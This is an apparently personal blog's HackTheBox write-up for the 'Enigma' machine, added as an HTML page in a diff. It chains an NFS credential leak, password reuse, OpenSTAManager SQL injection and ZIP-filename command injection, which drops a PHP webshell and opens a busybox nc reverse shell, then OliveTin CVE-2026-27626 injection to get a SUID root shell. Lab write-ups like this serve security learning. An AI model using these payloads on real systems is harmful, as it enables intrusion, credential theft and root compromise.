@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/enigma.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] Enigma - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-easy">easy</span>
+                    <span class="article-cat">· linux / web</span>
+                </div>
+
+                <h1>Enigma</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">Enigma</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Linux</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">nfs export leak</span>
+                    <span class="tag">roundcube password reuse</span>
+                    <span class="tag">openstamanager sqli + zip rce</span>
+                    <span class="tag">olivetin command injection (cve-2026-27626)</span>
+                </div>
+
+                <img src="../../images/hackthebox/enigma/index.png" alt="Enigma Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+                <h2>Recon</h2>
+
+                <p>Starting with <code>nmap</code>. Alongside SSH and an nginx site there is a Dovecot mail stack (POP3/IMAP with their TLS variants) and, more interestingly, an exposed RPC/NFS surface.</p>
+
+                <pre><code>[enigma] nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- enigma.htb
+Nmap scan report for enigma.htb (10.129.26.67)
+Host is up (0.27s latency).
+PORT      STATE SERVICE  VERSION
+22/tcp    open  ssh      OpenSSH 9.6p1 Ubuntu 3ubuntu13.16 (Ubuntu Linux; protocol 2.0)
+80/tcp    open  http     nginx 1.24.0 (Ubuntu)
+|_http-title: Enigma Corp \xE2\x80\x94 Managed IT Solutions
+110/tcp   open  pop3     Dovecot pop3d
+111/tcp   open  rpcbind  2-4 (RPC #100000)
+| rpcinfo:
+|   100003  3,4         2049/tcp   nfs
+|   100005  1,2,3      45281/tcp   mountd
+143/tcp   open  imap     Dovecot imapd (Ubuntu)
+993/tcp   open  ssl/imap Dovecot imapd (Ubuntu)
+995/tcp   open  ssl/pop3 Dovecot pop3d
+2049/tcp  open  nfs      3-4 (RPC #100003)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</code></pre>
+
+                <p>NFS is running, so the first thing to check is what it hands out. There is one world readable export:</p>
+
+                <pre><code>[enigma] showmount -e enigma.htb
+Export list for enigma.htb:
+/srv/nfs/onboarding *</code></pre>
+
+                <p>Mounting it locally reveals a single onboarding document:</p>
+
+                <pre><code>[enigma] sudo mount -t nfs enigma.htb:/srv/nfs/onboarding /mnt/enigma
+[enigma] ls -la /mnt/enigma
+-rw-r--r-- 1 root root 1751 Feb 19 16:53 New_Employee_Access.pdf</code></pre>
+
+                <h2>Exploitation</h2>
+
+                <p>The PDF is a "New Employee System Access" sheet for one Kevin Mitchell, and it contains working webmail credentials plus the company's onboarding password convention:</p>
+
+                <pre><code>Webmail Access
+URL:      http://mail001.enigma.htb
+Username: kevin
+Password: Enigma2024!
+Please change your password upon first login.</code></pre>
+
+                <p>After adding <code>mail001.enigma.htb</code> to <code>/etc/hosts</code>, those credentials log straight into a Roundcube webmail. Kevin's inbox holds a welcome note from <strong>Sarah</strong> in Accounts. The onboarding sheet said the password is a default that users are expected to change, and Sarah never did, so the same <code>Enigma2024!</code> logs into her mailbox too.</p>
+
+                <p>Sarah's inbox is where the chain moves forward. It contains a thread titled "Re: OpenSTAManager Access Request" from IT support with credentials for an internal app:</p>
+
+                <pre><code>URL:      http://support_001.enigma.htb
+Username: admin
+Password: Ne3s4rtars78s</code></pre>
+
+                <p>Adding <code>support_001.enigma.htb</code> to <code>/etc/hosts</code>, the admin credentials log into an <strong>OpenSTAManager</strong> instance running version <strong>2.9.8</strong>.</p>
+
+                <h3>SQL injection (GHSA-q6g3-fv43-m2w6)</h3>
+
+                <p>OpenSTAManager 2.9.8 has an authenticated SQL injection in <code>pdfgen.php</code>, where <code>id_anagrafica</code> flows unsanitised into the query builder in <code>src/Database.php</code>. The endpoint normally returns an mPDF-generated document, and a simple broken quote confirms the injection:</p>
+
+                <pre><code>http://support_001.enigma.htb/pdfgen.php?ptype=scadenzario&amp;id_anagrafica=1"%20--%20</code></pre>
+
+                <p>I captured an authenticated request with the injection marker on <code>id_anagrafica</code> and fed it to <code>sqlmap</code> to dump the users table:</p>
+
+                <pre><code>[enigma] cat sqli.req
+GET /pdfgen.php?ptype=scadenzario&amp;id_anagrafica=1* HTTP/1.1
+Host: support_001.enigma.htb
+Cookie: PHPSESSID=ajc3714u7gked86f5ti930q5vl
+...
+
+[enigma] sqlmap -r sqli.req --batch -T zz_users --dump</code></pre>
+
+                <pre><code>Database: openstamanager
+Table: zz_users
++----+------------------+---------+--------------------------------------------------------------+----------+
+| id | email            | enabled | password                                                     | username |
++----+------------------+---------+--------------------------------------------------------------+----------+
+| 1  | admin@enigma.htb | 1       | $2y$10$rTJVUNyGGKPlhw2cFdf5AeDHVMhnIChddcHx2XxVLMQS2KsuSz4Pu | admin    |
+| 2  | haris@enigma.htb | 1       | $2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC | haris    |
++----+------------------+---------+--------------------------------------------------------------+----------+</code></pre>
+
+                <p>The <code>haris</code> bcrypt hash cracks instantly against <code>rockyou.txt</code>, which becomes important later for lateral movement:</p>
+
+                <pre><code>[enigma] hashcat -m 3200 hash /usr/share/wordlists/rockyou.txt
+$2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC:bestfriends</code></pre>
+
+                <h3>Authenticated RCE via ZIP import (GHSA-25fp-8w8p-mx36)</h3>
+
+                <p>The same version has an authenticated remote code execution in the electronic invoice import feature. The importer extracts an uploaded ZIP and reuses the archived filename inside a shell command without sanitising it, so a filename crafted with shell metacharacters breaks out of the intended command. This small script builds the malicious archive: the entry name closes the original command with <code>"</code>, chains a command that writes a PHP webshell into the web accessible <code>files/</code> directory, then swallows the rest with a trailing <code>echo</code>:</p>
+
+                <pre><code>import zipfile
+
+cmd = "cd files &amp;&amp; echo '&lt;?php system($_GET[\"c\"]); ?&gt;' &gt; SHELL.php"
+malicious_filename = f'invoice.p7m";{cmd};echo ".p7m'
+
+with zipfile.ZipFile('exploit.zip', 'w') as zf:
+    zf.writestr(malicious_filename, b"DUMMY_P7M_CONTENT")</code></pre>
+
+                <p>Generate the archive, then in OpenSTAManager open the electronic invoice module (<code>controller.php?id_module=14#tab_48</code>), pick "Importazione FE" on the right, and upload <code>exploit.zip</code>. When the importer processes it, the injected command drops <code>SHELL.php</code>, which is now reachable and executes commands:</p>
+
+                <pre><code>[enigma] curl "http://support_001.enigma.htb/files/SHELL.php?c=id"
+uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
+
+                <p>Start a listener and trigger a <code>busybox nc</code> reverse shell through the same parameter:</p>
+
+                <pre><code>[enigma] curl "http://support_001.enigma.htb/files/SHELL.php?c=busybox+nc+10.10.15.227+35337+-e+sh"</code></pre>
+
+                <pre><code>[enigma] nc -lnvp 35337
+Connection received on 10.129.26.67 36100
+id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
+
+                <h2>Post Exploitation</h2>
+
+                <p>Foothold as <code>www-data</code>. The <code>kevin</code> and <code>sarah</code> system accounts are disabled (<code>su</code> returns "This account is currently not available"), but the password cracked out of the OpenSTAManager database belongs to <code>haris</code>, and that one is a real login:</p>
+
+                <pre><code>www-data@enigma:/home$ su haris
+Password: bestfriends
+haris@enigma:~$ id
+uid=1001(haris) gid=1001(haris) groups=1001(haris)
+haris@enigma:~$ cat ~/user.txt</code></pre>
+
+                <h2>Privilege Escalation</h2>
+
+                <p>Enigma runs <strong>OliveTin</strong>, a web dashboard whose entire job is to run admin-defined shell commands, as root on <code>127.0.0.1:1337</code>. Its config sets <code>authRequireGuestsToLogin: false</code> and <code>defaultPermissions.exec: true</code>, so any unauthenticated "guest" who can reach the port can trigger actions, and as <code>haris</code> we can reach loopback.</p>
+
+                <p>One defined action, <code>backup_database</code>, builds a <code>mysqldump</code> command from three arguments:</p>
+
+                <pre><code>shell: mysqldump -u {{ db_user }} -p'{{ db_pass }}' {{ db_name }} &gt; /opt/backups/backup.sql
+arguments:
+  - db_user: ascii_identifier   # locked to [A-Za-z0-9_]
+  - db_pass: password           # NOT sanitized
+  - db_name: ascii_identifier   # locked down</code></pre>
+
+                <p>This is <a href="https://github.com/OliveTin/OliveTin/security/advisories/GHSA-49gm-hh7w-wfvf">CVE-2026-27626</a>. OliveTin sanitises argument values with <code>checkShellArgumentSafety()</code>, which blocks shell metacharacters for most types but skips the <code>password</code> type entirely. So <code>db_pass</code> is a free injection point, and it sits inside single quotes (<code>-p'...'</code>) in the command, so closing the quote with <code>'</code> lets us append our own command. I set the SUID bit on <code>/bin/bash</code>:</p>
+
+                <pre><code>haris@enigma:/tmp$ cat &gt; /tmp/.p.json &lt;&lt;'EOF'
+{"actionId":"backup_database","arguments":[{"name":"db_user","value":"backup_svc"},{"name":"db_pass","value":"x'; chmod +s /bin/bash; echo '"},{"name":"db_name","value":"production"}]}
+EOF
+
+haris@enigma:/tmp$ curl -s -X POST http://127.0.0.1:1337/api/StartActionAndWait \
+    -H 'Content-Type: application/json' --data @/tmp/.p.json</code></pre>
+
+                <p>The <code>mysqldump</code> itself errors out, but by then our injected <code>chmod +s /bin/bash</code> has already run as root. That leaves a SUID root shell one command away:</p>
+
+                <pre><code>haris@enigma:/tmp$ ls -la /bin/bash
+-rwsr-sr-x 1 root root 1446024 Mar 31  2024 /bin/bash
+haris@enigma:/tmp$ bash -p
+bash-5.2# id
+uid=1001(haris) gid=1001(haris) euid=0(root) egid=0(root)
+bash-5.2# cat /root/root.txt</code></pre>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // Enigma</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
